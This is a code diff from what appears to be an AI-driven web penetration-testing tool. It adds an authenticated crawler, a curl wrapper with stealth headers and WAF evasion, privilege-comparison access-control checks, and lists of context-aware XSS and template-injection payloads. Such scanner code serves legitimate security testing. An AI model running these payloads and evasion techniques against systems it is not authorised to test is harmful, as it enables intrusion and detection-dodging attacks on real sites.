+                        f"[high] BROKEN ACCESS CONTROL — anonymous user receives the SAME privileged "
+                        f"content as the authenticated session at {url} "
+                        f"(anon {anon[1]}B ≈ session {low[1]}B); the auth gate is not enforced.")
+                elif not low and not high:
+                    # Narrowed markers (admin/dashboard/console/…) + a substantive, non-login 200 to an
+                    # anonymous request is a high-risk signal on its own; rated medium because we cannot
+                    # prove the page isn't intentionally public without an authenticated view to compare.
+                    findings.append(
+                        f"[medium] BROKEN ACCESS CONTROL (likely) — anonymous user receives a substantive "
+                        f"HTTP 200 ({anon[1]}B, not a login/deny page) at privileged endpoint {url}. "
+                        f"Provide a session (set_auth/login) to confirm, but an admin-named page served with "
+                        f"no authentication is high-risk.")
+            # (2) Low-priv sees the same privileged content as high-priv AND anon CANNOT → vertical
+            # privilege escalation (low shouldn't get high-only content). If anon reaches the same
+            # content too, it's just a shared/public page, not priv-esc.
+            if sensitive and _reachable(low) and _reachable(high) and _similar(low, high):
+                if not _reachable(anon):
+                    findings.append(
+                        f"[high] PRIVILEGE ESCALATION — low-privilege session gets the same privileged "
+                        f"content as the high-privilege session at {url} (sizes {low[1]}≈{high[1]}), while "
+                        f"anonymous access is blocked.")
+                # if anon also reaches it, the page is effectively public → not reported
+
+        out = []
+        if findings:
+            out.append("[!!!] ACCESS CONTROL ISSUES:")
+            out.extend(f"  {x}" for x in dict.fromkeys(findings))
+        else:
+            out.append("[*] No broken-access-control signal across the tested identities.")
+        out.append("\nIdentity matrix (status/bytes):")
+        out.extend(rows)
+        return True, self._truncate("\n".join(out))
+
+    def _tool_crawl_and_extract_params(self, args: dict) -> tuple[bool, str]:
+        """Deterministic, authenticated crawler that builds the real testable attack
+        surface — the piece the LLM used to have to improvise by eyeballing raw HTML
+        one page at a time (and the reason the supervisor had to ban the invented
+        ``crawl_and_extract_params`` name). Now it is a real tool.
+
+        BFS over same-host links using the auth-aware ``_curl`` (so it walks the
+        AUTHENTICATED app when a session is set), extracts forms + query parameters
+        from every page, folds in historical URLs from ``waybackurls`` when present,
+        and feeds all of it through the engine's proven ``_extract_knowledge`` so the
+        exploitation phase gets a concrete param inventory instead of guesses.
+        Static assets and logout/delete links are skipped so the crawl neither wastes
+        budget nor destroys its own session.
+        """
+        import urllib.parse as _up
+        start = self._validate_url(args.get("url", "")) or self._get_target()
+        if not start:
+            return False, "ERROR: no URL/target to crawl"
+        if not start.startswith("http"):
+            start = "http://" + start
+        try:
+            max_pages = int(args.get("max_pages", 25))
+        except (TypeError, ValueError):
+            max_pages = 25
+        max_pages = max(1, min(max_pages, 60))
+        host = _up.urlparse(start).netloc
+
+        seen, frontier, crawled = set(), [start], 0
+        param_urls, forms = set(), set()
+
+        def _keep(u: str) -> bool:
+            low = u.lower()
+            if any(low.split("?")[0].endswith(e) for e in self._CRAWL_SKIP_EXT):
+                return False
+            if any(a in low for a in self._CRAWL_AVOID):
+                return False
+            return _up.urlparse(u).netloc == host
+
+        while frontier and crawled < max_pages:
+            u = frontier.pop(0)
+            if u in seen or not _keep(u):
+                continue
+            seen.add(u)
+            out, err, _ = self._curl(u, include_response_headers=False, follow=True, timeout=15)
+            body = out or ""
+            crawled += 1
+            if not body:
+                continue
+            # Feed the FULL page to the shared extractor (forms/params/links → KB).
+            try:
+                if self._engine_ref and hasattr(self._engine_ref, "_extract_knowledge"):
+                    self._engine_ref._extract_knowledge("crawl_and_extract_params", {}, body)
+            except Exception as _e:
+                logger.debug(f"[crawl] ingest failed: {_e}")
+            if "?" in u:
+                param_urls.add(u)
+            # Discover new links + forms
+            for m in re.finditer(r"""(?:href|action)=["']([^"'#\s]+)["']""", body, re.I):
+                link = _up.urljoin(u, m.group(1))
+                link = link.split("#")[0]
+                if "?" in link and _keep(link):
+                    param_urls.add(link)
+                if link not in seen and _keep(link) and len(seen) + len(frontier) < max_pages * 4:
+                    frontier.append(link)
+            for fm in re.finditer(r'<form\b([^>]*)>(.*?)</form>', body, re.I | re.S):
+                attrs, inner = fm.group(1), fm.group(2)
+                am = re.search(r'action=["\']([^"\']*)["\']', attrs, re.I)
+                mm = re.search(r'method=["\']([^"\']*)["\']', attrs, re.I)
+                action = _up.urljoin(u, (am.group(1) if am else u))
+                method = (mm.group(1).upper() if mm and mm.group(1) else "GET")
+                names = re.findall(
+                    r'<(?:input|select|textarea)\b[^>]*\bname=["\']([^"\']+)["\']', inner, re.I)
+                if names:
+                    forms.add(f"{method} {action}  [{', '.join(dict.fromkeys(names))}]")
+                    if method == "GET" and names:
+                        # Turn GET-form fields into concrete testable URLs.
+                        q = "&".join(f"{n}=1" for n in dict.fromkeys(names))
+                        param_urls.add(f"{action.split('?')[0]}?{q}")
+
+        # Fold in historical parameterized URLs from waybackurls (best-effort).
+        try:
+            wb, _, _ = self._ssh(
+                f"echo {self._sanitize_shell_arg(host)} | waybackurls 2>/dev/null "
+                f"| grep '?' | head -80", timeout=30)
+            for line in (wb or "").splitlines():
+                line = line.strip()
+                if line and host in line and _keep(line):
+                    param_urls.add(line)
+        except Exception:
+            pass
+
+        # Persist param URLs to the KB directly too (authoritative, untruncated).
+        try:
+            if self._engine_ref and hasattr(self._engine_ref, "kb"):
+                kb = self._engine_ref.kb
+                for pu in param_urls:
+                    pu = _normalize_url(pu)
+                    if pu not in kb.urls_discovered:
+                        kb.urls_discovered.append(pu)
+                    base = pu.split("?")[0]
+                    for pn, pv in re.findall(r'[?&](\w+)=([^&"\'<>\s]*)', pu):
+                        pe = f"{base}?{pn}={pv}"
+                        if pe not in kb.parameters_found:
+                            kb.parameters_found.append(pe)
+        except Exception as _e:
+            logger.debug(f"[crawl] kb persist failed: {_e}")
+
+        lines = [f"[*] Crawled {crawled} page(s) on {host} "
+                 f"({'authenticated' if self._auth_cookies or self._auth_headers else 'unauthenticated'})."]
+        if forms:
+            lines.append(f"\nFORMS ({len(forms)}):")
+            lines.extend(f"  {f}" for f in list(forms)[:20])
+        if param_urls:
+            lines.append(f"\nPARAM URLs ({len(param_urls)}) — test these with sqlmap_url/xss_test/lfi_test/etc.:")
+            lines.extend(f"  {u}" for u in sorted(param_urls)[:40])
+        if not forms and not param_urls:
+            lines.append("No forms or parameterized URLs discovered — try gobuster_dir first, or a deeper max_pages.")
+        return True, self._truncate("\n".join(lines))
+
+    def _curl(
+        self,
+        url: str,
+        *,
+        method: Optional[str] = None,
+        data: Optional[str] = None,
+        headers: Optional[dict] = None,
+        extra: str = "",
+        post_pipe: str = "",
+        follow: bool = True,
+        include_response_headers: bool = True,
+        head: bool = False,
+        timeout: int = 15,
+        use_http2: bool = True,
+        use_auth: bool = True,
+        use_waf: bool = True,
+        use_stealth: bool = True,
+        silent: bool = True,
+    ) -> tuple[str, str, int]:
+        """Central authenticated curl builder — the single entry point for every
+        HTTP request the web handlers make over SSH.
+
+        WHY: previously each handler hand-wrote its own ``curl`` string and only
+        ~15/84 of them carried the session cookie / auth headers, so the majority
+        of web tests (xss, sqli, csrf, cors, lfi, ssrf, open-redirect, headers…)
+        silently ran UNAUTHENTICATED even after ``set_auth``/``login`` — missing
+        everything behind a login, which is where most real-world bugs live.
+
+        This helper injects, for EVERY request:
+          - the session cookie jar (``self._auth_cookies``)
+          - custom auth headers (``self._auth_headers``, e.g. Bearer tokens)
+          - HTTP/2 when the target supports it
+          - WAF-evasion flags/headers once a WAF has been fingerprinted
+        while still letting a caller opt out (``use_auth=False`` for the
+        unauthenticated baseline half of a differential test).
+
+        ``extra`` is a trusted, caller-supplied literal flag string (e.g.
+        ``"--max-redirs 0"``) placed before the URL; ``post_pipe`` is a trusted
+        literal appended AFTER the URL (e.g. ``"| head -200"``) for handlers that
+        cap output at the source. The URL and any ``data``/``headers`` values are
+        always shell-escaped. Returns ``(stdout, stderr, exit_code)`` like
+        :meth:`_ssh`.
+        """
+        if not url:
+            return "", "ERROR: empty URL", 1
+        cmd = "curl"
+        if silent:
+            cmd += " -s"
+        if head:
+            cmd += " -I"
+        elif include_response_headers:
+            cmd += " -i"
+        if follow:
+            cmd += " -L"
+        if method and method.upper() != "GET":
+            cmd += f" -X {method.upper()}"
+        if data is not None:
+            cmd += f" -d {self._sanitize_shell_arg(data)}"
+        if headers:
+            for k, v in headers.items():
+                cmd += f" -H {self._sanitize_shell_arg(f'{k}: {v}')}"
+        if use_stealth:
+            cmd += self._stealth_flags()
+        if use_auth:
+            cmd += self._get_cookie_flag() + self._get_auth_header_flags()
+        if use_waf:
+            cmd += self._get_waf_curl_flags()
+        if use_http2:
+            cmd += self._get_http2_flag(url)
+        if extra:
+            cmd += f" {extra}"
+        cmd += f" {self._sanitize_shell_arg(url)}"
+        if post_pipe:
+            cmd += f" {post_pipe}"
+        result = self._ssh(cmd, timeout=timeout)
+        # Feed the RAW response (headers included) to the WAF detector so header-only
+        # fingerprints (cf-ray, x-iinfo, server: cloudflare) are caught deterministically
+        # — the engine's body-only analysis missed Cloudflare entirely on ginandjuice.
+        try:
+            if (include_response_headers or head) and result and result[0]:
+                waf = self._get_waf()
+                if waf:
+                    waf.analyze_response(result[0])
+        except Exception:
+            pass
+        return result
+
+    def _stealth_flags(self) -> str:
+        """Baseline stealth on EVERY request (deterministic, not AI-driven) so the scan
+        blends in with normal browser traffic instead of being flagged by a WAF on
+        sight. Rotates a real Chrome/Firefox/Safari UA and sends the Accept /
+        Accept-Language / Sec-Fetch headers a real browser sends. WAF-specific evasion
+        (tamper, IP-spoof headers, encodings) is layered ON TOP via _get_waf_curl_flags
+        once a WAF is actually fingerprinted."""
+        import random
+        ua = random.choice(self._REAL_USER_AGENTS)
+        parts = [
+            f"-A {self._sanitize_shell_arg(ua)}",
+            "-H 'Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8'",
+            "-H 'Accept-Language: en-US,en;q=0.9'",
+            "-H 'Sec-Fetch-Dest: document'",
+            "-H 'Sec-Fetch-Mode: navigate'",
+            "-H 'Sec-Fetch-Site: none'",
+            "-H 'Sec-Fetch-User: ?1'",
+            "-H 'Upgrade-Insecure-Requests: 1'",
+        ]
+        return " " + " ".join(parts)
+
+    def _get_target(self) -> str:
+        """Resolve the scan target from the engine back-reference.
+
+        ToolExecutor has no ``target`` attribute of its own (only the engine does),
+        so bare ``self.target`` inside a handler is a latent AttributeError that
+        ``execute()``'s try/except silently swallows — the reason api_spec's host
+        fallback never actually worked. Always resolve through here instead.
+        """
+        t = getattr(self, "target", "")
+        if not t and self._engine_ref is not None:
+            t = getattr(self._engine_ref, "target", "")
+        return t or ""
+
+    @staticmethod
+    def _set_url_param(url: str, param: str, raw_value: str, *, encode: bool = True) -> str:
+        """Return `url` with `param` set to `raw_value`, REPLACING any existing value of that param
+        and PRESERVING every sibling query parameter (mirrors web_audit InsertionPoint.mutate,
+        mode='replace'). This is the single correct URL builder for every injection site — the old
+        ad-hoc `f"{url}?{p}=v" if '?' not in url else f"{url}&{p}=v"` idiom produced duplicate params
+        (`?id=1&id=payload`, dropped on first-wins backends) or, worse, a malformed double-`?`
+        (`?id=1?id=payload`) that no triager can reproduce.
+
+        encode=True (default) url-encodes `raw_value` exactly once. Pass encode=False for payloads that
+        are DELIBERATELY pre-percent-encoded (CRLF `%0d%0a…`, double-encoded `..%252f`, `%00`) so they
+        reach the server at the intended encoding level instead of being re-quoted (`%` -> `%25`)."""
+        import urllib.parse as _up
+        try:
+            sp = _up.urlsplit(url)
+        except Exception:
+            # not a parseable URL — fall back to a well-formed single-param append
+            sep = "&" if ("?" in url) else "?"
+            v = _up.quote(raw_value, safe="") if encode else raw_value
+            return f"{url}{sep}{param}={v}"
+        pairs = _up.parse_qsl(sp.query, keep_blank_values=True)
+        out, found = [], False
+        for k, ov in pairs:
+            if k == param:
+                if not found:            # replace first occurrence, drop any duplicates
+                    out.append((k, raw_value)); found = True
+            else:
+                out.append((k, ov))
+        if not found:
+            out.append((param, raw_value))
+        if encode:
+            query = _up.urlencode(out, quote_via=_up.quote)
+        else:
+            # keep pre-encoded values verbatim; only the newly-set param carries raw_value
+            query = "&".join(f"{k}={v}" for k, v in out)
+        return _up.urlunsplit((sp.scheme, sp.netloc, sp.path, query, sp.fragment))
+
+    def _pick_param(self, url: str, args: dict) -> tuple[str, str, str]:
+        """Resolve (base_url, param, baseline_value). Uses an explicit 'param' arg, else the first
+        query parameter already in the URL. The returned base_url is the FULL original URL (query
+        intact) so _inject_get can REPLACE the target param in place via _set_url_param while
+        PRESERVING every sibling parameter — the old version stripped the query, dropping siblings
+        and testing the param out of its real context (false negatives on multi-param endpoints)."""
+        param = re.sub(r'[^A-Za-z0-9_\-\[\]]', '', str(args.get("param", "")))[:60]
+        bval = "1"
+        if "?" in url:
+            _, q = url.split("?", 1)
+            first = None
+            for kv in q.split("&"):
+                if "=" in kv:
+                    k, v = kv.split("=", 1)
+                    if not first:
+                        first = (k, v)
+                    if param and k == param:
+                        bval = v or "1"
+            if not param and first:
+                param, bval = first[0], (first[1] or "1")
+        return url, param, bval
+
+    def _inject_get(self, base: str, param: str, payload: str) -> str:
+        """Build a GET test URL with `param`=`payload`, replacing any existing value of that param
+        and keeping siblings (via the single correct builder _set_url_param)."""
+        return self._set_url_param(base, param, payload, encode=True)
+
+    def _is_anti_csrf_param(self, name: str) -> bool:
+        """Anti-CSRF/session-token param check (module-level impl, shared with the
+        engine's auto-detect) — such params must not be flagged for SQLi/XSS."""
+        return _param_is_anti_csrf(name)
+
+    def _identify_sql_error(self, body: str) -> str:
+        low = (body or "").lower()
+        for engine, sigs in self._SQL_ERROR_SIGNATURES.items():
+            if any(s in low for s in sigs):
+                return engine
+        return ""
+
+    @staticmethod
+    def _looks_like_block(body: str) -> bool:
+        """Heuristic: does this response look like a WAF block / rate-limit / generic error page
+        rather than a real application response? Boolean- and diff-based oracles must reject these —
+        a 429/403 block served to the FALSE probe otherwise reads as a phantom length-divergence
+        'vulnerability'. Empty bodies are treated as blocked (no evidence to reason over)."""
+        if not body or not body.strip():
+            return True
+        b = body.lower()
+        markers = ("access denied", "request blocked", "request rejected", "forbidden",
+                   "not acceptable", "rate limit", "too many requests", "429 ", "captcha",
+                   "attention required", "cloudflare", "web application firewall", "mod_security",
+                   "modsecurity", "incapsula", "imperva", "akamai", "unusual traffic",
+                   "has been blocked", "your request looks")
+        return any(m in b for m in markers)
+
+    @staticmethod
+    def _len_ratio(a: str, b: str) -> float:
+        """Similarity by length (1.0 == identical length). Cheap, robust to dynamic
+        content vs. the large deltas boolean-SQLi / NoSQLi bypass produce."""
+        la, lb = len(a or ""), len(b or "")
+        if la == 0 and lb == 0:
+            return 1.0
+        return min(la, lb) / max(la, lb) if max(la, lb) else 1.0
+
+    def _timed_request(self, url: str, *, method=None, data=None, timeout: int = 25) -> tuple[float, str]:
+        """(elapsed_seconds, http_status) for one request — for time-based blind
+        detection. Auth-aware; body discarded server-side (-o /dev/null)."""
+        out, err, _ = self._curl(
+            url, method=method, data=data, include_response_headers=False, follow=False,
+            extra="-o /dev/null -w '%{time_total}|%{http_code}'", timeout=timeout)
+        m = re.search(r'([\d.]+)\|(\d{3})', out or "")
+        if m:
+            return float(m.group(1)), m.group(2)
+        return 0.0, "0"
+
+    def _already_tested(self, tool: str, url: str, param: str = "") -> bool:
+        """Hard per-(tool, endpoint, param) guard for EXPENSIVE tools so the agent
+        cannot loop the same heavy test — one live scan fired sqlmap at the same
+        endpoint 7× (~minutes each). Normalises the URL first so '/fi/.?page=' and
+        '/fi/?page=' count as one. Records on first call; True means 'already run'."""
+        try:
+            base = _normalize_url(url).split("?", 1)[0]
+        except Exception:
+            base = url
+        if not param:
+            try:
+                base_full = _normalize_url(url)
+                q = base_full.split("?", 1)[1] if "?" in base_full else ""
+                param = ",".join(sorted(k.split("=")[0] for k in q.split("&") if k))
+            except Exception:
+                param = ""
+        key = f"{tool}::{base}::{param}"
+        if key in self._tested_targets:
+            return True
+        self._tested_targets.add(key)
+        return False
+
+    @staticmethod
+    def _render_crawl_to_extra(page_result: dict, spa_result: dict, headers: dict = None,
+                              raw_api_calls: list = None) -> list[dict]:
+        """PURE converter: turn a ModernWebScanner render result into web_audit `extra_requests`
+        [{method,url,body,content_type,headers}] so the deterministic auditor actively tests the
+        dynamic endpoints the HTTP crawler can't see. Reads EVERY source ModernWebScanner exposes:
+        raw api_calls (intercepted XHR/fetch WITH post bodies), categorized api_endpoints/api_calls,
+        navigable links, forms, and SPA unique_endpoints. Kept pure (no browser) so it is unit-testable."""
+        import urllib.parse as _up
+        extra, seen = [], set()
+
+        def _add(method: str, u: str, body: str = "", ctype: str = ""):
+            if not u or not str(u).startswith("http"):
+                return
+            u = str(u).split("#")[0]
+            key = (method, u, bool(body))
+            if key in seen or len(extra) >= 150:
+                return
+            seen.add(key)
+            extra.append({"method": method, "url": u, "body": body or "",
+                          "content_type": ctype, "headers": dict(headers or {})})
+
+        def _ctype_of(pd: str) -> str:
+            s = (pd or "").lstrip()
+            if s[:1] in "{[":
+                return "json"
+            return "form" if "=" in (pd or "") else ""
+
+        # richest source first: raw intercepted XHR/fetch (carries the POST body + content-type)
+        for c in (raw_api_calls or []):
+            pd = c.get("post_data") or ""
+            _add((c.get("method") or "GET").upper(), c.get("url", ""), pd, _ctype_of(pd))
+
+        for src in (page_result or {}, spa_result or {}):
+            # categorized api endpoints (url+method, body dropped by categorization) — both key spellings
+            for c in (src.get("api_endpoints") or []) + (src.get("api_calls") or []):
+                _add((c.get("method") or "GET").upper(), c.get("url", ""), "", "")
+            # navigable links discovered after JS render (a[href], data-href, onclick) — GET endpoints
+            for u in (src.get("links") or [])[:60]:
+                _add("GET", u)
+            for f in (src.get("forms") or []):
+                act = f.get("action") or ""
+                m = (f.get("method") or "GET").upper()
+                inputs = {i.get("name"): (i.get("value") or "test")
+                          for i in (f.get("inputs") or []) if i.get("name")}
+                if m == "POST":
+                    _add("POST", act, _up.urlencode(inputs), "form")
+                elif inputs:
+                    p = _up.urlparse(act)
+                    merged = _up.parse_qsl(p.query, keep_blank_values=True) + list(inputs.items())
+                    _add("GET", p._replace(query=_up.urlencode(merged)).geturl())
+            for u in (src.get("unique_endpoints") or [])[:40]:
+                _add("GET", u)
+        return extra
+
+    def _render_crawl_endpoints(self, url: str, headers: dict = None, max_pages: int = 10,
+                                timeout_s: int = 60) -> tuple[list, str]:
+        """Best-effort headless render-crawl (Playwright): render the page, intercept XHR/fetch, crawl
+        SPA routes, and return (extra_requests, note). Never raises — degrades to ([], reason) when
+        Playwright is unavailable or the render fails/times out, so the deterministic audit always runs."""
+        if ModernWebScanner is None:
+            return [], "render-crawl skipped (Playwright not installed)"
+        try:
+            pf = self._browser_preflight(url)
+            if pf:
+                return [], f"render-crawl skipped ({pf})"
+        except Exception:
+            pass
+        try:
+            import asyncio
+            import concurrent.futures
+            scanner = ModernWebScanner(headless=True)
+
+            async def _go():
+                page = await scanner.scan_page(url)
+                spa = {}
+                try:
+                    spa = await scanner.crawl_spa(url, max_pages=max_pages)
+                except Exception:
+                    spa = {}
+                # raw intercepted XHR/fetch (with post bodies) accumulate on the scanner across BOTH
+                # scan_page and crawl_spa — the categorized result dicts drop the body, so grab these.
+                raw = list(getattr(scanner, "api_calls", []) or [])
+                return page, spa, raw
+
+            with concurrent.futures.ThreadPoolExecutor(max_workers=1) as pool:
+                page, spa, raw = pool.submit(asyncio.run, _go()).result(timeout=timeout_s)
+        except Exception as e:
+            return [], f"render-crawl failed: {type(e).__name__}: {str(e)[:80]}"
+        extra = self._render_crawl_to_extra(page, spa, headers, raw_api_calls=raw)
+        return extra, f"render-crawl: {len(extra)} dynamic endpoint(s)/form(s) discovered"
+
+    def _browser_preflight(self, url: str) -> Optional[str]:
+        """Return an actionable message if the browser (local Playwright) cannot be
+        used for ``url``, else None. Routes the agent to the Kali-based curl tools
+        instead of letting a browser tool fail silently."""
+        if self._local_can_reach(url):
+            return None
+        out, _, _ = self._curl(url, head=True, timeout=8)
+        if out and out.strip():
+            return ("[browser unavailable for this target] Playwright runs on THIS host, which "
+                    f"cannot reach {url} — but Kali can. Use crawl_and_extract_params / fetch_page / "
+                    "xss_test / browser_xss-equivalent curl tools instead (they execute via Kali and "
+                    "DO reach the target).")
+        return (f"[unreachable] {url} responds neither from this host nor from Kali. "
+                "Confirm the target is up and in scope before browser scanning.")
+
+    def _local_can_reach(self, url: str, timeout: int = 6) -> bool:
+        """Can the LOCAL host (where Playwright runs) actually reach ``url``?
+
+        The curl-based tools execute on the Kali box over SSH, but the browser
+        tools drive Playwright IN THIS PROCESS. When the two have different network
+        views (very common: Kali is on the target VLAN, the host is not, or the
+        host is behind a TLS-inspecting proxy) the browser tools would silently
+        return empty pages. A 4xx/5xx is still 'reachable' — we only care that an
+        HTTP response comes back at all.
+        """
+        try:
+            import urllib.request as _r, urllib.error as _e
+            req = _r.Request(url, headers={"User-Agent": "Mozilla/5.0"})
+            try:
+                _r.urlopen(req, timeout=timeout)
+                return True
+            except _e.HTTPError:
+                return True  # got an HTTP status → reachable
+        except Exception:
+            return False
+
+    def _fetch_identity(self, url: str, cookie_str: str = "") -> tuple:
+        """Fetch ``url`` AS a specific identity (explicit Cookie, no shared jar) and
+        return (status, body_size, is_login_or_denied, body). ``cookie_str`` empty ==
+        anonymous. Used to compare what different privilege levels can actually reach."""
+        hdrs = {"Cookie": cookie_str} if cookie_str else None
+        out, err, _ = self._curl(
+            url, headers=hdrs, use_auth=False, include_response_headers=True,
+            follow=False, timeout=15)
+        resp = out or err or ""
+        m = re.search(r'http/\d(?:\.\d)?\s+(\d{3})', resp, re.I)
+        status = m.group(1) if m else "0"
+        parts = resp.split("\r\n\r\n", 1)
+        head = parts[0].lower() if parts else ""
+        body = parts[1] if len(parts) > 1 else ""
+        low = body.lower()
+        is_login = False
+        if status in ("301", "302", "303", "307", "308"):
+            loc = re.search(r'location:\s*(.+)', head)
+            if loc and any(k in loc.group(1).lower()
+                           for k in ("login", "signin", "sign-in", "auth", "sso")):
+                is_login = True
+        if (('type="password"' in low or "type='password'" in low)
+                and any(k in low for k in ("login", "sign in", "log in"))):
+            is_login = True
+        if any(k in low for k in ("please log in", "please sign in", "must be logged in",
+                                  "unauthorized", "access denied", "forbidden",
+                                  "not authorized", "permission denied")):
+            is_login = True
+        return status, len(body), is_login, body
+
+    def _is_sensitive_path(self, url: str) -> bool:
+        low = url.lower()
+        return any(m in low for m in self._SENSITIVE_PATH_MARKERS)
+
+    def _sensitive_urls_from_kb(self) -> list:
+        urls = []
+        try:
+            if self._engine_ref and hasattr(self._engine_ref, "kb"):
+                for u in self._engine_ref.kb.urls_discovered:
+                    if self._is_sensitive_path(u) and u not in urls:
+                        urls.append(u)
+        except Exception:
+            pass
+        return urls
+
+    def _ingest_web_audit(self, seed: str, result: dict):
+        """Fold web_audit's deterministic output into the KB: discovered URLs/params
+        become testable surface, and confirmed (or high-confidence) findings flow
+        through the engine's verifier + FP/dedup guards like any other finding."""
+        eng = self._engine_ref
+        if not eng or not hasattr(eng, "kb"):
+            return
+        try:
+            for u in result.get("discovered", []):
+                nu = _normalize_url(u)
+                if nu and nu not in eng.kb.urls_discovered:
+                    eng.kb.urls_discovered.append(nu)
+                if "?" in (nu or ""):
+                    base = nu.split("?")[0]
+                    for pn, pv in re.findall(r'[?&](\w+)=([^&"\'<>\s]*)', nu):
+                        pe = f"{base}?{pn}={pv}"
+                        if pe not in eng.kb.parameters_found:
+                            eng.kb.parameters_found.append(pe)
+        except Exception as _e:
+            logger.debug(f"[web_audit ingest urls] {_e}")
+
+        sev_ok = {"critical", "high", "medium", "low", "info"}
+        for f in result.get("findings", []):
+            try:
+                verified = bool(f.get("verified"))
+                conf = float(f.get("confidence", 0) or 0)
+                # Ingest confirmed findings, or high-confidence passive ones; leave low-conf
+                # passive noise (missing-header spam etc.) in the text summary only.
+                if not verified and conf < 0.7:
+                    continue
+                raw_cat = (f.get("category") or "web").lower()
+                cat = self._WEB_AUDIT_CAT_MAP.get(raw_cat, raw_cat)
+                sev = (f.get("severity") or "medium").lower()
+                if sev not in sev_ok:
+                    sev = "medium"
+                furl = f.get("url", "") or seed
+                fparam = f.get("param", "")
+                fnd = Finding(
+                    id=f"F{len(eng.kb.findings) + 1:03d}",
+                    severity=sev, category=cat,
+                    title=f"{cat.upper()} in '{fparam}' - {furl.split('/')[-1].split('?')[0][:40]}" if fparam
+                          else f"{cat.upper()} - {furl.split('/')[-1].split('?')[0][:40] or furl}",
+                    description=f"web_audit {f.get('technique', '')} (deterministic engine, "
+                                f"verified={verified}, confidence={conf:.2f})",
+                    evidence=str(f.get("evidence", ""))[:600],
+                    url=furl, tool_used="web_audit",
+                    timestamp=datetime.now().isoformat(),
+                    exploitable=verified,
+                )
+                eng._verify_and_add_finding(
+                    fnd, "web_audit", {"url": furl, "param": fparam},
+                    str(f.get("evidence", "")), tool_confirmed=verified)
+            except Exception as _e:
+                logger.debug(f"[web_audit ingest finding] {_e}")
+
+    def _xss_context_payloads(self, url: str, param: str) -> tuple[list, set]:
+        """Reflect a benign alphanumeric marker, locate WHERE it lands in the
+        response, and return breakout payloads tailored to that context (HTML text,
+        tag attribute, inside <script>, or HTML comment). Context-aware testing finds
+        reflected XSS that a single generic ``<script>`` payload misses (e.g. input
+        reflected inside an attribute value or a JS string) and picks the exact
+        breakout sequence for each — far deeper than firing one payload blindly."""
+        import urllib.parse as _up
+        import uuid as _uuid
+        marker = "zqx" + _uuid.uuid4().hex[:8]
+        can = _uuid.uuid4().hex[:6]
+        tu = self._set_url_param(url, param, marker, encode=True)
+        out, _, _ = self._curl(tu, include_response_headers=False, follow=False, timeout=15)
+        body = out or ""
+        if marker not in body:
+            return [], set()
+        contexts, payloads = set(), []
+        for m in re.finditer(re.escape(marker), body):
+            i = m.start()
+            pre = body[max(0, i - 160):i]
+            if pre.rfind("<script") > pre.rfind("</script"):          # inside <script>
+                contexts.add("js")
+                payloads += [f"</script><svg onload=alert({can})>", f"';alert({can})//",
+                             f"\";alert({can})//", f"</script><script>alert({can})</script>"]
+            elif pre.rfind("<!--") > pre.rfind("-->"):                # inside HTML comment
+                contexts.add("comment")
+                payloads += [f"--><svg onload=alert({can})>", f"--><script>alert({can})</script>"]
+            elif pre.rfind("<") > pre.rfind(">"):                     # inside a tag (attribute)
+                q = None
+                for ch in reversed(pre):
+                    if ch in "\"'":
+                        q = ch
+                        break
+                    if ch in "<=":
+                        break
+                if q:
+                    contexts.add("attribute")
+                    payloads += [f"{q}><svg onload=alert({can})>",
+                                 f"{q} autofocus onfocus=alert({can}) x={q}",
+                                 f"{q} onmouseover=alert({can}) x={q}"]
+                else:
+                    contexts.add("tag")
+                    payloads += [f"><svg onload=alert({can})>", f" onmouseover=alert({can}) "]
+            else:                                                     # plain HTML text
+                contexts.add("html")
+                payloads += [f"<svg onload=alert({can})>", f"<img src=x onerror=alert({can})>"]
+        seen, uniq = set(), []
+        for p in payloads:
+            if p not in seen:
+                seen.add(p)
+                uniq.append(p)
+        return uniq, contexts
+
+    def _summarize_web_surface(self, raw: str, base_url: str) -> str:
+        """Build a compact, testable map of forms + parameterized URLs from a full
+        HTML body. Emitted at the top of fetch_page output so the LLM sees a
+        concrete attack surface (which params to fuzz on which endpoints) instead
+        of having to scrape raw HTML by eye."""
+        if not raw:
+            return ""
+        try:
+            host = self._get_target().replace("http://", "").replace("https://", "").rstrip("/")
+        except Exception:
+            host = ""
+        forms, param_urls = [], []
+        seen_pu = set()
+        # Forms: method + action + input names
+        for fm in re.finditer(r'<form\b([^>]*)>(.*?)</form>', raw, re.I | re.S):
+            attrs, inner = fm.group(1), fm.group(2)
+            am = re.search(r'action=["\']([^"\']*)["\']', attrs, re.I)
+            mm = re.search(r'method=["\']([^"\']*)["\']', attrs, re.I)
+            action = (am.group(1) if am else "").strip() or base_url
+            method = (mm.group(1).upper() if mm and mm.group(1) else "GET")
+            names = re.findall(
+                r'<(?:input|select|textarea)\b[^>]*\bname=["\']([^"\']+)["\']', inner, re.I)
+            if names:
+                forms.append(f"  {method} {action}  inputs: {', '.join(dict.fromkeys(names))}")
+        # Parameterized links (?a=b) pointing at the in-scope host
+        for m in re.finditer(r"""(?:href|action|src)=['"]([^'"]*\?[^'"]+)['"]""", raw, re.I):
+            u = m.group(1)
+            if not u.startswith("http") and host:
+                u = f"http://{host}/{u.lstrip('./')}"
+            if u not in seen_pu and (not host or host in u):
+                seen_pu.add(u)
+                param_urls.append(u)
+        if not forms and not param_urls:
+            return ""
+        lines = ["[DISCOVERED ATTACK SURFACE]"]
+        if forms:
+            lines.append(f"FORMS ({len(forms)}):")
+            lines.extend(forms[:15])
+        if param_urls:
+            lines.append(f"PARAM URLs ({len(param_urls)}):")
+            lines.extend(f"  {u}" for u in param_urls[:20])
+        return "\n".join(lines)
+
+    def _tool_xss_test(self, args: dict) -> tuple[bool, str]:
+        url = self._validate_url(args.get("url", ""))
+        if not url:
+            return False, "ERROR: Invalid URL"
+        param = args.get("param", "")
+        user_payload = args.get("payload", "")
+        import urllib.parse
+        # Context-aware first pass: detect where the parameter is reflected and try
+        # breakout payloads matched to that exact context before the generic list.
+        ctx_payloads, contexts = self._xss_context_payloads(url, param) if param else ([], set())
+        # Comprehensive XSS payload list for bug bounty
+        payloads = [
+            '<script>alert(1)</script>',
+            '"><script>alert(1)</script>',
+            "'-alert(1)-'",
+            '<img src=x onerror=alert(1)>',
+            '"><img src=x onerror=alert(1)>',
+            '<svg onload=alert(1)>',
+            '"><svg/onload=alert(1)>',
+            "javascript:alert(1)//",
+            '<details open ontoggle=alert(1)>',
+            '{{7*7}}',  # Template injection check
+            '${7*7}',   # Template literal
+            '<img src=x onerror=prompt(1)>',
+            '"onmouseover="alert(1)',
+            "';alert(String.fromCharCode(88,83,83))//",
+        ]
